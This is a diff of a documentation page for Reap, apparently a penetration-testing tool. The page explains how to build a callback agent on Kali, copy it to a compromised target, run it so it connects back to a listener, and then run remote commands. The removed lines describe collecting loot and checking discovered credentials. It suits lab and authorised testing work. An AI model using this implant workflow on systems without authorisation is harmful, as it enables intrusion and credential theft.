@@ -1,92 +1,50 @@
-# Connect a target to Reap
+# Connect a target with one file
 
-You need a working shell on the target and Reap installed on Kali. Reap creates one file to copy to that target. You do not install Go or Python on the target.
+[Install Reap with the prepared download](README.md#install-reap) on Kali first. You need a working shell and a way to copy one file to the target. You do not need to install anything on the target.
 
 ## 1. Make the file on Kali
 
-Open Reap:
-
-```bash
-reap
-```
-
-At the `reap>` prompt, type:
+Open Reap in your **Kali terminal** using the install steps above. At the **`reap>` prompt**, type:
 
 ```text
 agent
 ```
 
-Reap asks for:
+Enter **your Kali address** that the target can reach, such as your lab VPN IP. Choose Linux PC or server (x86-64), Windows PC or server (x64), or Linux ARM (ARM64). Reap prints the path to the file and the commands to run.
 
-- Your Kali IP address that the target can reach. In a VPN lab, use your VPN IP, such as `10.10.14.2`.
-- The type of target: Linux PC, Linux ARM, or Windows PC.
+## 2. Copy the file to the target
 
-Reap prints the file it created and the next commands. For a typical Linux target, the file is `reap-agent`. For Windows, it is `reap-agent.exe`.
+Using the access you already have, copy only the file Reap printed. By default it is `reap-agent` on Linux or `reap-agent.exe` on Windows. Keep the filename and treat the file as private: it contains its connection settings.
 
-## 2. Copy that file to the target
+## 3. Start the listener in Reap on Kali
 
-Use the file transfer method you already have. Copy just `reap-agent` or `reap-agent.exe`.
-
-The connection settings are already inside it. Keep the filename so the commands below work as written.
-
-## 3. Start waiting on Kali
-
-In Reap:
+At the **`reap>` prompt**, type:
 
 ```text
 agent listen
 ```
 
-Keep this running while you start the target file. Reap waits for 60 seconds. If it stops waiting, run the same command again.
+This waits for your latest agent. If you made several, use the named `agent listen` command that Reap printed. You have 60 seconds to run the file on the target. If time runs out, start the listener again.
 
 ## 4. Run the file on the target
 
-In the **Linux target shell**, change to the directory where you copied the file and run:
+In the **Linux target shell**, go to the folder where you copied the file and run:
 
 ```bash
-chmod +x reap-agent
+chmod +x ./reap-agent
 ./reap-agent
 ```
 
-For **Windows**, run this in the target's PowerShell from the directory containing the file:
+In **Windows PowerShell on the target**, go to that folder and run:
 
 ```powershell
 .\reap-agent.exe
 ```
 
-Leave the agent running. On Kali, Reap reports the connection and returns to its prompt.
+If your Windows shell is Command Prompt, run `reap-agent.exe` from that same folder.
 
-## Work in Reap
+Leave the file running. When Reap reports `Connected`, type `!whoami` at the **`reap>` prompt** to check which account the target session uses. Then try `enum --brief` to look around.
 
-These commands go in **Reap on Kali**:
+When you're finished, type `exit` in Reap or press Ctrl+C on the target to close the connection. Remove the copied file from the target. It does not install a service.
 
-```text
-enum
-run
-findings
-!whoami
-```
-
-`enum` shows what is on the target. `run` collects loot and checks discovered credentials. `findings` shows the results. A command beginning with `!` runs on the connected target.
-
-When finished, use `exit` in Reap or Ctrl-C in the target shell to close the connection. Delete the copied file from the target. The agent does not install itself as a service.
-
-## Next time
-
-To reconnect using the same file, run `agent listen` in Reap, then run the file on the target again. `agent show` repeats its instructions.
-
-To make a new Linux agent without the setup questions, use your reachable IP:
-
-```text
-agent create 10.10.14.2
-```
-
-If that filename already exists, add `--output new-agent` to choose another name. Run the new name on the target.
-
-For Windows, add `--target windows`. For Linux ARM, add `--target linux-arm64`.
-
-`agent list` shows your saved setups. `agent show NAME` repeats a setup's instructions, and `agent listen NAME` waits for it. Use the name shown by `agent list`. The saved settings stay on Kali when you close Reap, so you can reuse the copied file.
-
-If Reap reports that ready-to-run files are missing, use the [prepared build installation](USAGE.md#install-a-prepared-build-with-the-agent).
-
-For connection errors, different ports, and output paths, see [agent options and troubleshooting](USAGE.md#agent-options-and-saved-setups).
+See [usage](USAGE.md#inspect-and-save-results) for what to run next, [saved setups](USAGE.md#saved-agent-setups) to reconnect, or [troubleshooting](USAGE.md#troubleshooting) if the agent won't connect.
